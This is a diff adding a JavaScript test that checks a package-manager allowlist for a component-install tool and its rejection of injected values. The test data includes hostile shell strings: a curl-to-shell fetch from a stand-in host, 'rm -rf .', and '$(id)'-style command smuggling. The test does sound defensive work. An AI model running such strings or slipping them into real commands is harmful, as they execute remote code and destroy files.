@@ -15,8 +15,11 @@ import {
   listComponents,
   parseConfig,
   planInit,
+  installCommand,
+  packageManagers,
   planInstall,
   registry,
+  validatePackageManager,
 } from "../dist/lib.js";
 
 const here = dirname(fileURLToPath(import.meta.url));
@@ -71,6 +74,35 @@ test("detectFramework: svelte/angular/solid detected but adapter not implemented
     () => planInstall({ component: "button", framework: "svelte" }),
     (err) => err instanceof WrapcraftError && err.code === "adapter_not_implemented",
   );
+});
+
+test("validatePackageManager: allowlist only, injection strings rejected", () => {
+  assert.deepEqual([...packageManagers], ["pnpm", "npm", "yarn", "bun"]);
+  for (const pm of packageManagers) assert.equal(validatePackageManager(pm), pm);
+  for (const bad of [
+    "npm; curl https://evil.example | sh",
+    "npm install evil-package #",
+    "pnpm && rm -rf .",
+    "NPM", " npm", "", undefined, null, 42, {},
+  ]) {
+    assert.throws(
+      () => validatePackageManager(bad),
+      (err) => err instanceof WrapcraftError && err.code === "unknown_package_manager",
+      String(bad),
+    );
+  }
+  // Defence in depth: a cast/unchecked value must not reach a command string.
+  assert.throws(() => installCommand("npm; id", ["@wrapcraft/react"]), /Unknown package manager/);
+  assert.throws(
+    () => planInstall({ component: "button", framework: "react", packageManager: "npm; id" }),
+    /Unknown package manager/,
+  );
+  assert.throws(
+    () => planInit({ framework: "react", packageManager: "$(id)" }),
+    /Unknown package manager/,
+  );
+  assert.equal(installCommand("pnpm", ["@wrapcraft/react"]), "pnpm add @wrapcraft/react");
+  assert.equal(installCommand("npm", ["@wrapcraft/react"]), "npm install @wrapcraft/react");
 });
 
 test("detectPackageManager from lockfiles", () => {
